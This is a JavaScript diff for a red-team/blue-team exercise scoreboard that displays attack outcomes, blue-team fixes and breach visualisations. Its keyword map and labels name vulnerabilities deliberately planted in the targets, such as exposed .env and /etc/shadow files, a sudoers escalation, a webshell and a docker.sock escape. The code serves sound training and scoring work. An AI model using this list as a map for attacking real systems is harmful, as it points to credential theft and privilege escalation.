+      return Date.parse(timeOf(a)) - Date.parse(timeOf(b));
+    });
+    var kept = [];
+    for (var i = 0; i < sorted.length; i++) {
+      var cur = sorted[i];
+      var next = sorted[i + 1];
+      if (next && sourceOf(cur) === sourceOf(next)) {
+        var gap = Date.parse(timeOf(next)) - Date.parse(timeOf(cur));
+        if (gap >= 0 && gap < BURST_WINDOW_MS) {
+          continue; // 緊接在後有同來源的更新事件，這筆是被合併掉的片段
+        }
+      }
+      kept.push(cur);
+    }
+    return kept;
+  }
+
+  // 紅隊行動結果三色，跟頂列統計 tile（成功/失敗/未知）、圖說用同一組
+  // 配色，維持一致。unknown 用中性灰——basis="none"，沒有 exit code
+  // 也沒有對應 checker.py 檢查可以判定，見 analysis.py 的
+  // _determine_outcome()。
+  var OUTCOME_STYLE = {
+    success: { dot: "#37e08a", glow: "rgba(55,224,138,0.6)", badgeLabel: "成功" },
+    failed: { dot: "#ff4d5e", glow: "rgba(255,77,94,0.6)", badgeLabel: "失敗" },
+    unknown: { dot: "var(--color-neutral-500)", glow: "rgba(147,151,171,0.5)", badgeLabel: "未知" }
+  };
+
+  // issue #81/#82：紅隊時間軸——每筆是 /analysis 的 outcomes[]（單筆紅隊
+  // 行動 + 判定出的 status/basis/technique/severity），紅藍完全獨立行動
+  // 之後不再跟藍隊配對顯示。雜訊／短時間窗突發過濾沿用舊版同一套邏輯。
+  //
+  // 過濾邏輯抽成獨立函式（issue #83 追蹤到的真 bug）：頂列統計數字之前
+  // 直接信任後端 data.successes/failures/unknown，但那是「未過濾」的原始
+  // 筆數，時間軸畫面卻套了 isNoiseMessage/collapseBurstsBySource 過濾——
+  // 兩邊口徑不一致，畫面上數字對不起來。現在頂列統計、明細卡片
+  // （metricList）、時間軸三處一律吃這支函式過濾後的同一份陣列，保證
+  // 「看得到幾筆」跟「數字寫幾」永遠一致。
+  function filterRedOutcomes(outcomes) {
+    var rows = (outcomes || []).filter(function (o) {
+      return o.red && !isNoiseMessage(o.red.message);
+    });
+    return collapseBurstsBySource(rows,
+      function (o) { return o.red.source; },
+      function (o) { return o.red.observed_at; });
+  }
+
+  function buildRedTimeline(filteredOutcomes) {
+    return filteredOutcomes.slice().reverse().map(function (o) {
+      return {
+        time: fmtTime(o.red.observed_at),
+        label: typeLabel(o.red, o.technique) || "(unclassified)",
+        // script 錄影工具自己印的連線起訖橫幅在這裡也要清乾淨，跟 Shell
+        // 面板（refreshRedShell/refreshBlueShell）用同一支 formatShellMessage()
+        // ——這兩個時間軸是新面板，容易忘記套用，這裡刻意加上。
+        message: formatShellMessage(o.red.message),
+        source: o.red.source,
+        registrantName: rosterByContainer[o.red.source],
+        status: o.status, // success / failed / unknown，analysis.py 判定
+        // basis="check"：有對照到藍隊漏洞判分（checker.py），代表這個
+        // 漏洞現在真的還在，不只是指令跑成功——比 basis="exit_code"
+        // （只看終端機離開碼，證明不了有沒有實質影響）更有把握。這種
+        // 「真的攻擊成功」在時間軸上用金框凸顯，見 renderRedTimeline()。
+        verifiedSuccess: o.status === "success" && o.basis === "check"
+      };
+    });
+  }
+
+  // 藍隊時間軸——藍隊沒有「成功/失敗」概念（issue #81：紅藍完全獨立
+  // 行動，藍隊只是各自修自己的靶機），純粹是獨立的行動紀錄。
+  // blue.remediation（checker.py 驗證過真的修好，見
+  // blue_score_receiver.py）特別標成「已修復」、用綠色圓點——這是藍隊
+  // 自己的有意義的里程碑，跟一般 cmdlog 逐行紀錄（blue.event）視覺上
+  // 區分開。
+  // checker.py 大約每 5~10 秒才重新檢查一次（見 blue_score_receiver.py
+  // 的 DEFAULT_POLL_INTERVAL），blue.remediation（確認修好）通常緊接在
+  // 藍隊自己打的那句指令後面幾秒出現——時間軸上兩筆幾乎同時講同一件
+  // 事，容易讓人以為是兩個不相關的動作。這裡把緊接在 remediation 前面、
+  // 同來源的那筆原始指令從顯示中拿掉（保留 remediation，訊息更清楚交代
+  // 是哪個檢查項目修好了），真資料庫繼續完整存，純顯示層去重，跟
+  // isNoiseMessage()／collapseBurstsBySource() 同一種取捨。
+  //
+  // issue #86：只憑「時間在窗口內、還沒被排到」不夠——藍隊如果在 20 秒內
+  // 打了不只一句有意義指令，時間最接近的那句不保證就是真正觸發修復的
+  // 那句。要求候選指令的內容至少命中 CHECK_ID_REMEDIATION_KEYWORDS 裡這個
+  // check_id 對應的關鍵字才頂掉，見 candidateMatchesCheckId()；沒有關鍵字
+  // 對照或內容沒命中，寧可兩筆都留著，不要頂錯。
+  var REMEDIATION_MERGE_WINDOW_MS = 20000;
+
+  // check_id（"vuln1"~"vuln7"，見 blue_score_receiver.py 的 _check_label()／
+  // blue.remediation 事件的 metadata.check_id）→ 這項檢查修復時，指令內容
+  // 合理會提到的關鍵字。detections.py 的 DetectionRule.remediation_keywords
+  // 對這 7 個 check 全部刻意留空（那個欄位是給沒有 checker.py 對照表的
+  // 規則用的泛用回應關鍵字，跟這裡「這句指令有沒有提到這個漏洞的目標
+  // 物件」是不同用途，見該檔案 related_check_ids／remediation_keywords 的
+  // 互斥註解），這裡另外維護一份，跟上面 TECHNIQUE_LABELS 同樣的取捨：
+  // 後端已經有結構化資料，前端另外維護一份給顯示邏輯用的對照表。
+  //
+  // vuln6（webshell 加分題）故意不填——後門檔名任意（shell.php／cmd.php／
+  // 隨機檔名都有可能，見 detections.py webshell-upload-target 規則的
+  // 註解），沒有可靠關鍵字可用，寧可這個 check 永遠不合併、兩筆都留著。
+  var CHECK_ID_REMEDIATION_KEYWORDS = {
+    vuln1: [".env"],
+    vuln2: ["/etc/shadow", "shadow"],
+    vuln3: ["sudoers", "visudo"],
+    vuln4: ["internal_hosts"],
+    vuln5: ["system_backup.sh"],
+    vuln7: ["docker.sock", "privileged"]
+  };
+
+  function candidateMatchesCheckId(candidateMessage, checkId) {
+    var keywords = CHECK_ID_REMEDIATION_KEYWORDS[checkId];
+    if (!keywords) return false;
+    var text = String(candidateMessage || "").toLowerCase();
+    return keywords.some(function (kw) { return text.indexOf(kw) !== -1; });
+  }
+
+  // check_id（"vuln1_env_perm" 這種完整形式，取底線前的字首）→ 人類可讀的
+  // 關卡名稱，跟 blue_score_receiver.py 的 _CHECK_LABELS／_check_label()
+  // 逐字對照（見該檔案），純顯示用途，不影響判定邏輯。
+  var CHECK_ID_LABELS = {
+    vuln1: ".env 權限修復",
+    vuln2: "/etc/shadow 權限修復",
+    vuln3: "sudoers 提權漏洞修復",
+    vuln4: "DB 內網憑證清除",
+    vuln5: "cron 腳本權限修復",
+    vuln6: "webshell 後門封鎖",
+    vuln7: "docker socket 逃逸修復"
+  };
+
+  function checkIdLabel(checkId) {
+    if (!checkId) return "";
+    var prefix = String(checkId).split("_")[0];
+    return CHECK_ID_LABELS[prefix] || "";
+  }
+
+  function buildBlueTimeline(events) {
+    var rows = (events || []).filter(function (e) {
+      return !isNoiseMessage(e.message) && !isConnectionBanner(e.message);
+    });
+    rows = collapseBurstsBySource(rows,
+      function (e) { return e.source; },
+      function (e) { return e.observed_at; });
+    var dropped = new Set();
+    // 被頂掉的候選指令內容——「已修復」那行原本顯示 checker.py 自己合成
+    // 的句子（"checker.py: .env 權限修復 已修復"），使用者要求改成藍隊
+    // 實際打的那句指令，讀起來才知道是誰、打了什麼才修好，不是只看到
+    // 系統自動產生的固定文字。用 Map（不是 event_id 字串）當 key，跟
+    // dropped 那個 Set 一樣靠物件參照比對，同一輪 rows 裡物件參照穩定。
+    var remediationCommandText = new Map();
+    rows.forEach(function (r) {
+      if (r.event_type !== "blue.remediation") return;
+      var checkId = r.metadata && r.metadata.check_id;
+      var rTime = Date.parse(r.observed_at);
+      // issue #86 後續：不能只看「時間上最接近」的那一句——藍隊可能在
+      // 20 秒窗口內先打了真正修復的指令，之後又多打了幾句不相關的（如
+      // whoami），最接近 remediation 的反而是不相關那句。改成蒐集窗口內
+      // 全部候選、由近到遠排序，取第一句「內容真的命中 check_id 關鍵字」
+      // 的——不放寬判定門檻（還是要關鍵字命中才頂掉），只是搜尋範圍從
+      // 1 句放寬到整個窗口，讓 a99 這種「真正修復指令不是最後一句」的
+      // 情況也能正確合併。已經被別的 remediation 頂掉的候選跳過，避免
+      // 同一句指令被兩筆 remediation 重複認領。
+      var candidates = [];
+      rows.forEach(function (e) {
+        if (e === r || e.event_type === "blue.remediation" || e.source !== r.source) return;
+        if (dropped.has(e)) return;
+        var gap = rTime - Date.parse(e.observed_at);
+        if (gap >= 0 && gap < REMEDIATION_MERGE_WINDOW_MS) candidates.push(e);
+      });
+      candidates.sort(function (a, b) { return Date.parse(b.observed_at) - Date.parse(a.observed_at); });
+      var match = candidates.find(function (e) { return candidateMatchesCheckId(e.message, checkId); });
+      if (match) {
+        dropped.add(match);
+        remediationCommandText.set(r, match.message);
+      }
+    });
+    rows = rows.filter(function (e) { return !dropped.has(e); });
+    return rows.slice().reverse().map(function (e) {
+      var isRemediation = e.event_type === "blue.remediation";
+      var rawMessage = isRemediation && remediationCommandText.has(e)
+        ? remediationCommandText.get(e)
+        : e.message;
+      var checkLabel = isRemediation ? checkIdLabel(e.metadata && e.metadata.check_id) : "";
+      return {
+        time: fmtTime(e.observed_at),
+        label: isRemediation ? ("已修復" + (checkLabel ? " - " + checkLabel : "")) : (typeLabel(e, null) || "(unclassified)"),
+        message: formatShellMessage(rawMessage),
+        source: e.source,
+        registrantName: rosterByContainer[e.source],
+        remediation: isRemediation
+      };
+    });
+  }
+
+  // 類型標籤（第一行，白名單翻譯字串，維持原本 innerHTML 組法）+ 原始
+  // 輸出內容（第二行）的儲存格。第二行是紅隊在終端機打的原始指令／藍隊
+  // 原始日誌訊息，未經任何清洗，一律用 textContent 塞，不能跟第一行一樣
+  // 用字串接 innerHTML——這頁是投影給全場看的公開頁面，攻擊者打的字直接
+  // 進 HTML 會有 XSS 風險（跟 Red/Blue Shell 的 shellLine() 同一個理由）。
+  //
+  // rightTag：貼在 label 右邊的東西，藍隊是座位標籤（shellTagEl()），
+  // 紅隊是結果徽章——兩種隊伍要貼的內容不一樣，呼叫端自己組好一個 DOM
+  // 元素傳進來，這裡不寫死。
+  //
+  // issue #96 後續：verified-hit 金框改掛在整個 .t-row（見
+  // renderRedTimeline()），不是這裡的 .who——這個函式不用再管高亮邏輯。
+  function whoCell(dotColor, glowColor, label, rawMessage, rightTag) {
+    var cell = el("span", "who");
+    var main = el("span", "who-main", '<span class="dot" style="background:' + dotColor + '; box-shadow:0 0 12px ' + glowColor + ';"></span><span class="label">' + label + "</span>");
+    // rightTag：預先組好的 DOM 元素（座位標籤或結果徽章），margin-left:auto
+    // 讓它貼齊 .who-main 這個 flex row 最右邊——內容由呼叫端決定，這裡不
+    // 管是誰、不管文字，只負責掛上去。
+    if (rightTag) main.appendChild(rightTag);
+    cell.appendChild(main);
+    var raw = document.createElement("span");
+    raw.className = "raw";
+    raw.textContent = rawMessage || "";
+    cell.appendChild(raw);
+    return cell;
+  }
+
+  // 座位標籤（r01$／a02$ 這種，跟 Red/Blue Shell 面板同一套解析）＋登記
+  // 姓名——不是攻擊者/藍隊能控制的自由文字，但還是用 textContent 建立，
+  // 習慣上不要混用 innerHTML 拼字串。registrantName（issue #74）沒領號時
+  // 是 undefined，這時只顯示座位標籤本身，不多加括號。
+  function shellTagEl(shellName, registrantName) {
+    var tag = document.createElement("span");
+    tag.className = "shell-tag";
+    tag.textContent = registrantName ? shellName + "（" + registrantName + "）" : shellName;
+    return tag;
+  }
+
+  // 每筆事件先一行時間（+座位標籤），下面才是事件內容——欄位變窄後時間
+  // 跟內容並排的固定寬欄位太擠，改成堆疊（見 .t-row-head CSS）。
+  //
+  // issue #96 後續：座位標籤跟結果徽章交換位置——標籤（r03$）現在跟時間
+  // 同一行，結果徽章（成功/失敗/未知）改跟類型標籤同一行，使用者要求。
+  // 金框（verified-hit）也從只框 .who 改成框整個 .t-row，連時間那一行
+  // 一起包住，一樣是使用者要求。
+  function renderRedTimeline(rows) {
+    var host = document.getElementById("red-timeline-rows");
+    host.innerHTML = "";
+    rows.forEach(function (item) {
+      var row = el("div", "t-row red" + (item.verifiedSuccess ? " verified-hit" : ""));
+      var sc = OUTCOME_STYLE[item.status] || OUTCOME_STYLE.unknown;
+      var head = el("div", "t-row-head");
+      head.appendChild(el("span", "time", item.time));
+      head.appendChild(shellTagEl(redPromptFor(item.source), item.registrantName));
+      row.appendChild(head);
+      var badge = el("span", "outcome-badge " + item.status, sc.badgeLabel);
+      row.appendChild(whoCell(sc.dot, sc.glow, item.label, item.message, badge));
+      host.appendChild(row);
+    });
+  }
+
+  function renderBlueTimeline(rows) {
+    var host = document.getElementById("blue-timeline-rows");
+    host.innerHTML = "";
+    rows.forEach(function (item) {
+      var row = el("div", "t-row blue");
+      var head = el("div", "t-row-head");
+      head.appendChild(el("span", "time", item.time));
+      row.appendChild(head);
+      var dot = item.remediation ? "#37e08a" : "#4da6ff";
+      var glow = item.remediation ? "rgba(55,224,138,0.6)" : "rgba(77,166,255,0.6)";
+      var tag = shellTagEl(bluePromptFor(item.source), item.registrantName);
+      row.appendChild(whoCell(dot, glow, item.label, item.message, tag));
+      host.appendChild(row);
+    });
+  }
+
+  // issue #83：成功／失敗／未知三個 tile 點擊看明細（精簡版：只列時間+
+  // 類型），用這次輪詢已經抓到的 outcomes，不額外打 API。
+  var lastOutcomes = [];
+  var openTileMetric = null;
+
+  // issue #74：report-site 名冊快照，container（red-01／blue-a-01，見
+  // roster_receiver.py）對報名姓名的查表，讓時間軸座位標籤能並排顯示
+  // 真人姓名。用 container 當 key 是刻意的——跟 redPromptFor()/
+  // bluePromptFor() 解析的 item.source 是同一份原始字串（seat log
+  // 檔名），不用再另外轉換一次。沒接報名網站整合或還沒有人領號時
+  // /roster 是空清單，查表永遠 miss，退回純座位標籤，不會出錯。
+  var rosterByContainer = {};
+
+  async function refreshRoster(apiBase) {
+    // 名冊只在有人領號/釋放座位時變動（roster_receiver.py 自己 10 秒
+    // 才輪詢一次 admission），這裡不需要跟 /analysis 同樣的即時性，抓
+    // 失敗也不影響其他面板——跟 refreshRedShell/refreshBlueShell 同一種
+    // 「獨立 fetch，出錯就跳過這輪」風格。
+    try {
+      var res = await fetch(apiBase + "/roster");
+      if (!res.ok) return;
+      var rows = await res.json();
+      var next = {};
+      (rows || []).forEach(function (row) {
+        if (row.container) next[row.container] = row.name;
+      });
+      rosterByContainer = next;
+    } catch (err) {
+      // 保留上一輪的快取，不清空——名冊本來就不常變，暫時抓不到不該讓
+      // 畫面上已經顯示的姓名突然消失。
+    }
+  }
+
+  var METRIC_TITLES = { success: "成功", failed: "失敗", unknown: "未知", "blue-fixed": "藍隊已修復" };
+
+  // issue #95：跟藍隊時間軸「已修復」列同一份資料（buildBlueTimeline() 算
+  // 好的 remediation 列），refresh() 每輪更新，不是另外接一條資料源。
+  var lastBlueRemediations = [];
+
+  function metricList(metric) {
+    if (metric === "blue-fixed") return lastBlueRemediations;
+    return lastOutcomes.filter(function (o) { return o.red && o.status === metric; });
+  }
+
+  function closeTilePopup() {
+    var existing = document.querySelector(".tile-popup");
+    if (existing) existing.remove();
+    openTileMetric = null;
+  }
+
+  // 明細卡片共用的兩行式列：第一行時間＋標籤（type 欄一律用 textContent，
+  // 不管紅隊指令還是座位/姓名字串，都可能含使用者控制的文字，見
+  // whoCell() 同樣理由的說明），第二行是原始內容（指令／修復詳情）。
+  // 四格明細（成功/失敗/未知/藍隊已修復）現在都是這個形狀，不用各自
+  // 兜一份。
+  function popupRow(time, typeText, detailText) {
+    var row = el("div", "popup-row");
+    var t = document.createElement("span");
+    t.className = "time";
+    t.textContent = time;
+    row.appendChild(t);
+    var ty = document.createElement("span");
+    ty.className = "type";
+    ty.textContent = typeText;
+    row.appendChild(ty);
+    if (detailText) {
+      var detail = document.createElement("div");
+      detail.className = "popup-row-detail";
+      detail.textContent = detailText;
+      row.appendChild(detail);
+    }
+    return row;
+  }
+
+  function renderTilePopup(metric, anchorEl) {
+    var items = metricList(metric);
+    var popup = el("div", "tile-popup");
+    popup.appendChild(el("div", "popup-title", METRIC_TITLES[metric] + "・" + items.length + " 筆"));
+    if (items.length === 0) {
+      popup.appendChild(el("div", "popup-empty", "目前沒有資料"));
+    } else if (metric === "blue-fixed") {
+      // 這裡不用 .reverse()——lastBlueRemediations 來自 buildBlueTimeline()
+      // 的回傳值，那支函式自己最後一步已經 reverse 過（時間軸慣例：新的
+      // 排最上面），跟 lastOutcomes（evaluate_outcomes() 回傳的原始正序）
+      // 資料形狀不一樣，不能照抄下面那個分支的寫法。buildBlueTimeline()
+      // 算好的物件已經有 source／registrantName／label／message，這裡
+      // 不用重新查表，直接組字串。
+      items.forEach(function (item) {
+        var who = bluePromptFor(item.source) + (item.registrantName ? "（" + item.registrantName + "）" : "");
+        popup.appendChild(popupRow(item.time, who, item.label + (item.message ? "・" + item.message : "")));
+      });
+    } else {
+      // 使用者要求：成功/失敗/未知這三格明細也要看得到實際打的指令，
+      // 不是只有時間跟分類標籤——第二行放 o.red.message，原始內容一律
+      // textContent，理由同上。
+      items.slice().reverse().forEach(function (o) {
+        var typeText = typeLabel(o.red, o.technique) || "(unclassified)";
+        popup.appendChild(popupRow(fmtTime(o.red.observed_at), typeText, o.red.message));
+      });
+    }
+    anchorEl.appendChild(popup);
+  }
+
+  function toggleTilePopup(metric, anchorEl) {
+    if (openTileMetric === metric) {
+      closeTilePopup();
+      return;
+    }
+    closeTilePopup();
+    renderTilePopup(metric, anchorEl);
+    openTileMetric = metric;
+  }
+
+  // 每輪 /analysis 抓到新資料時，如果明細卡片還開著，就地重繪內容，
+  // 不然卡片會停在上一輪的舊清單，跟頁面其他地方（時間軸、tile 數字）
+  // 對不上。
+  function refreshOpenTilePopup() {
+    if (!openTileMetric) return;
+    var metric = openTileMetric;
+    var anchor = document.getElementById("tile-" + metric);
+    closeTilePopup();
+    renderTilePopup(metric, anchor);
+    openTileMetric = metric;
+  }
+
+  ["tile-success", "tile-failed", "tile-unknown", "tile-blue-fixed"].forEach(function (id) {
+    var tile = document.getElementById(id);
+    tile.addEventListener("click", function (evt) {
+      evt.stopPropagation();
+      toggleTilePopup(tile.dataset.metric, tile);
+    });
+  });
+
+  document.addEventListener("click", function (evt) {
+    var popup = document.querySelector(".tile-popup");
+    if (popup && popup.contains(evt.target)) return;
+    closeTilePopup();
+  });
+
+  // issue #96 第三版定案：DOM+CSS 3D 軌道視覺化，取代格子/液體池。借
+  // Metis 對外展示片 purple-ops-deck 的「原子軌道」構圖，只借位置演算法
+  // 跟視覺概念（球面費氏晶格分佈、環繞公轉），不是照抄它的 canvas
+  // 實作——這頁其他面板都是 DOM+CSS，換成 canvas 會讓既有的點擊展開/
+  // hover 手法在這一塊完全用不上，換一套技術不會少接資料的工，純粹多
+  // 背一套渲染邏輯，見 issue #96 討論記錄。
+
+  // /blue-scores、/blue-seats 給的是「容器」清單（blue-a-01／blue-b-01各
+  // 一筆），但一個座位算一個「靶機」——外網（blue-a）／內網（blue-b）是
+  // 同一個座位的兩台機器，不是兩個座位。直接拿原始筆數當分母會把每個
+  // 座位算兩次（5 個座位變成 10）。這裡去掉 blue-[ab]- 字首、只留座位
+  // 編號去重，才是真正的座位數。
+  function distinctBlueSeatCount(names) {
+    var seen = {};
+    (names || []).forEach(function (name) {
+      var seatNo = String(name || "").replace(/^blue-[ab]-/, "");
+      if (seatNo) seen[seatNo] = true;
+    });
+    return Object.keys(seen).length;
+  }
+
+  // 沒有真實席位資料時的保底顯示數量，跟舊版格子設計的常數一致——面板
+  // 不該在還沒有對局資料時整塊空白。
+  var orbitBlueNodes = []; // [{seatId, el, state}]，state：0 健康／1 外網／2 內網
+  var orbitRedNodes = {}; // seatId -> el
+  var orbitLastBlueIds = null; // 上次渲染用的座位清單，變動才重建球體
+  var orbitLastRedIds = null;
+  var orbitSeenBreachKeys = {}; // 已經放過光束動畫的 breach key，避免重播
+
+  var ORBIT_SPHERE_R = 20; // 藍隊球半徑，刻意收很小讓球黏成一團（使用者要求）
+  var ORBIT_RING_A_R = 118, ORBIT_RING_B_R = 142; // 紅隊軌道半徑，跟球體大小無關
+
+  function orbitEl(tag, cls) {
+    var n = document.createElement(tag);
+    if (cls) n.className = cls;
+    return n;
+  }
+
+  // 球面費氏晶格分佈——跟 Metis purple-ops-deck 用的是同一條公式，均勻
+  // 把 N 個座位鋪在球面上，不會出現極點擠成一堆的情況。
+  function buildOrbitSphere(seatIds) {
+    var sphere = document.getElementById("orbit-sphere");
+    if (!sphere) return;
+    sphere.innerHTML = "";
+    orbitBlueNodes = [];
+    var golden = Math.PI * (3 - Math.sqrt(5));
+    var n = seatIds.length || 1;
+    seatIds.forEach(function (seatId, i) {
+      var y = n === 1 ? 0 : 1 - (i / (n - 1)) * 2;
+      var rad = Math.sqrt(Math.max(0, 1 - y * y));
+      var theta = golden * i;
+      var x = Math.cos(theta) * rad * ORBIT_SPHERE_R;
+      var z = Math.sin(theta) * rad * ORBIT_SPHERE_R;
+      var yy = y * ORBIT_SPHERE_R;
+      var node = orbitEl("div", "blue-node");
+      node.style.transform = "translate3d(" + x.toFixed(1) + "px," + yy.toFixed(1) + "px," + z.toFixed(1) + "px)";
+      var face = orbitEl("div", "blue-node-face");
+      face.appendChild(orbitEl("div", "dot"));
+      face.appendChild(orbitEl("div", "ring"));
+      node.appendChild(face);
+      sphere.appendChild(node);
+      orbitBlueNodes.push({ seatId: seatId, el: node, state: 0 });
+    });
+  }
+
+  // 紅隊席位分兩層環，交錯分配——半徑固定不隨座位數變化（使用者確認
+  // 「紅隊在這個位子繞剛剛好」，不用跟著調）。
+  function buildOrbitRings(seatIds) {
+    var ringA = document.getElementById("orbit-ring-a");
+    var ringB = document.getElementById("orbit-ring-b");
+    if (!ringA || !ringB) return;
+    ringA.innerHTML = "";
+    ringB.innerHTML = "";
+    orbitRedNodes = {};
+    var onARing = seatIds.filter(function (_, i) { return i % 2 === 0; });
+    var onBRing = seatIds.filter(function (_, i) { return i % 2 === 1; });
+    [[onARing, ringA, ORBIT_RING_A_R], [onBRing, ringB, ORBIT_RING_B_R]].forEach(function (group) {
+      var ids = group[0], container = group[1], r = group[2];
+      ids.forEach(function (seatId, idx) {
+        var angle = (idx / Math.max(ids.length, 1)) * Math.PI * 2;
+        var x = Math.cos(angle) * r, z = Math.sin(angle) * r;
+        var node = orbitEl("div", "red-node");
+        node.style.transform = "translate3d(" + x.toFixed(1) + "px,0px," + z.toFixed(1) + "px)";
+        // face 抵銷會動的自轉、tilt 抵銷環本身固定的傾角，兩層都要建出來
+        // 才會生效——只建 face 沒有 tilt 的話，紅點看起來還是扁的（見
+        // styles.css 的 .red-node-tilt 註解）。
+        var face = orbitEl("div", "red-node-face");
+        face.appendChild(orbitEl("div", "red-node-tilt"));
+        node.appendChild(face);
+        container.appendChild(node);
+        orbitRedNodes[seatId] = node;
+      });
+    });
+  }
+
+  function sameIdList(a, b) {
+    if (!a || !b || a.length !== b.length) return false;
+    for (var i = 0; i < a.length; i++) { if (a[i] !== b[i]) return false; }
+    return true;
+  }
+
+  var orbitActiveRedEl = null;
+  function spawnOrbitBeam(fromEl, toEl) {
+    var scene = document.getElementById("orbit-scene");
+    if (!scene || !fromEl || !toEl) return;
+    var sceneRect = scene.getBoundingClientRect();
+    var fromRect = fromEl.getBoundingClientRect();
+    var toRect = toEl.getBoundingClientRect();
+    var x1 = fromRect.left + fromRect.width / 2 - sceneRect.left;
+    var y1 = fromRect.top + fromRect.height / 2 - sceneRect.top;
+    var x2 = toRect.left + toRect.width / 2 - sceneRect.left;
+    var y2 = toRect.top + toRect.height / 2 - sceneRect.top;
+    var dx = x2 - x1, dy = y2 - y1;
+    var len = Math.sqrt(dx * dx + dy * dy);
+    var angle = Math.atan2(dy, dx) * 180 / Math.PI;
+    var beam = orbitEl("div", "beam");
+    beam.style.left = x1 + "px";
+    beam.style.top = y1 + "px";
+    beam.style.width = len + "px";
+    beam.style.transform = "rotate(" + angle + "deg)";
+    scene.appendChild(beam);
+    setTimeout(function () { beam.remove(); }, 620);
+  }
+
+  // 主同步函式：breaches 是 /possible-breaches 原始清單，blueSeatIds／
+  // redSeatIds 是這輪真實座位編號。座位清單變動（席位進場/離場）才重建
+  // 球體/軌道，不然每輪 8 秒 poll 都整組砍掉重畫，球群位置會一直跳動。
+  //
+  // 顏色狀態是「每輪從目前的 breaches 資料重新算出來」，不是累積遞增的
+  // 旗標——這樣 breaches 縮短時（例如 /admin/clear 整場清空）球會正確
+  // 退回健康藍色，跟舊版格子/球群設計的行為一致，不會跟真實資料脫鉤。
+  function syncOrbit(breaches, blueSeatIds, redSeatIds) {
+    if (!sameIdList(blueSeatIds, orbitLastBlueIds)) {
+      buildOrbitSphere(blueSeatIds);
+      orbitLastBlueIds = blueSeatIds.slice();
+    }
+    if (!sameIdList(redSeatIds, orbitLastRedIds)) {
+      buildOrbitRings(redSeatIds);
+      orbitLastRedIds = redSeatIds.slice();
+    }
+
+    // 每個藍隊座位目前最嚴重的突破階段（1 外網／2 內網，兩者都沒有維持
+    // 0）——同一個座位可能同時有 blue-a-NN／blue-b-NN 兩筆各自的紀錄，
+    // 取比較嚴重的那個顯示。
+    var seatState = {};
+    (breaches || []).forEach(function (b) {
+      var seatNo = String(b.target_host || "").replace(/^blue-[ab]-/, "");
+      if (!seatNo) return;
+      var level = b.layer === "internal" ? 2 : 1;
+      if (!seatState[seatNo] || seatState[seatNo] < level) seatState[seatNo] = level;
+    });
+    orbitBlueNodes.forEach(function (node) {
+      var state = seatState[node.seatId] || 0;
+      var stateChanged = state !== node.state;
+      node.state = state;
+      node.el.classList.remove("ext", "int");
+      if (state === 1) node.el.classList.add("ext");
+      else if (state === 2) node.el.classList.add("int");
+      if (stateChanged && state > 0) {
+        node.el.classList.add("pulse");
+        setTimeout(function () { node.el.classList.remove("pulse"); }, 700);
+      }
+    });
+
+    // 光束動畫只在「這筆事件是第一次看到」時放一次，不是每輪 poll 都
+    // 重播——跟舊版球群用同一組 UNIQUE(seat, target_host, layer) 當識別碼。
+    (breaches || []).forEach(function (b) {
+      var key = (b.seat || "") + "|" + (b.target_host || "") + "|" + (b.layer || "");
+      if (orbitSeenBreachKeys[key]) return;
+      orbitSeenBreachKeys[key] = true;
+      var seatNo = String(b.target_host || "").replace(/^blue-[ab]-/, "");
+      var targetNode = orbitBlueNodes.find(function (n) { return n.seatId === seatNo; });
+      var sourceEl = orbitRedNodes[b.seat];
+      if (!targetNode || !sourceEl) return;
+      if (orbitActiveRedEl) orbitActiveRedEl.classList.remove("active");
+      orbitActiveRedEl = sourceEl;
+      sourceEl.classList.add("active");
+      spawnOrbitBeam(sourceEl, targetNode.el);
+      document.getElementById("orbit-hud-src").textContent = b.seat || "";
+      document.getElementById("orbit-hud-target").textContent = "座位 " + seatNo;
+      document.getElementById("orbit-hud-sub").textContent =
+        (b.layer === "internal" ? "內網橫向移動" : "外網突破") + " · 疑似入侵";
+      var hud = document.getElementById("orbit-hud");
+      hud.classList.remove("hud-in");
+      void hud.offsetWidth;
+      hud.classList.add("hud-in");
+    });
+  }
+
+  // externalCount／internalCount：issue #21 breach_detector.py 依 pivot
+  // 深度分出的兩層（見該檔 find_pivot_targets() docstring）。count 是
+  // 分母（藍隊座位數）——球體/軌道視覺化本身已經直接呈現顏色狀態，這裡
+  // 只負責文字數字列。
+  // issue #101 後續：分母改成呼叫端傳入 realCount/count（來自
+  // fetchActiveBlueSeatIds()，「真的連過線」的座位數），不是這裡自己
+  // 另外用 lastBlueScores/lastBlueSeatNames 算一次——球體跟這排數字要
+  // 用同一份座位清單，不然球數（3 顆）跟分母（可能是 5）會對不上。
+  function renderBreachPanel(externalCount, internalCount, fallenCount, realCount, count) {
+    externalCount = externalCount || 0;
+    internalCount = internalCount || 0;
+    fallenCount = fallenCount || 0;
+    realCount = realCount || 0;
+    count = count || BREACH_GRID_FALLBACK;
+    // 只有真的有對局資料（realCount > 0）才疊加疑似突破——沒有真實
+    // correlation 資料時 count 是保底假數字，疊上去會誤導。
+    var showSuspected = realCount > 0 && (externalCount > 0 || internalCount > 0);
+    var suspectedExternal = showSuspected ? Math.min(externalCount, count) : 0;
+    var suspectedInternal = showSuspected ? Math.min(internalCount, count) : 0;
+    // 這排數字（外網/內網/總入侵次數）一律顯示，不再綁 realCount===0 隱藏
+    // ——真實部署常常紅隊已經開始行動、藍隊座位卻還沒有人碰過任何一台
+    // （fetchActiveBlueSeatIds() 這時回空陣列，realCount 是 0），這排
+    // 數字整條藏起來反而讓面板看起來壞掉。count 本來就有
+    // BREACH_GRID_FALLBACK 保底，沒有真實座位資料時顯示「0/6」這種保底
+    // 分母，跟球體的保底邏輯（見 refreshBreachPanel）一致。
+    document.getElementById("breach-count-title").hidden = false;
+    document.getElementById("breach-count-line").hidden = false;
+    // issue #82：總入侵次數——不去重，兩個紅隊攻擊者都打穿同一台靶機算
+    // 兩次，跟外網/內網數字（去重、分母是靶機格數）是兩組不同語意的
+    // 數字，併在同一排顯示。
+    document.getElementById("breach-fallen-count").textContent = fallenCount;
+    document.getElementById("breach-count-external").textContent = suspectedExternal + "/" + count;
+    document.getElementById("breach-count-internal").textContent = suspectedInternal + "/" + count;
+  }
+
+  // /possible-breaches 是 issue #21 breach_detector.py 的啟發式 pivot
+  // 偵測結果（{seat, target_host, layer, observed_at} 清單，UNIQUE 是
+  // (seat, target_host)——每一列代表「這個攻擊者對這台靶機」，不是「這台
+  // 靶機」）。外網／內網數字列依 layer 分組、去重 target_host，餵給
+  // renderBreachPanel 算數字；issue #82 額外要求「總入侵次數」不去重
+  // ——兩個紅隊攻擊者都打穿同一台靶機要算兩次（使用者確認：「兩個紅隊
+  // 都打穿 B1 算打穿兩台」），直接用原始筆數（breaches.length）。另外
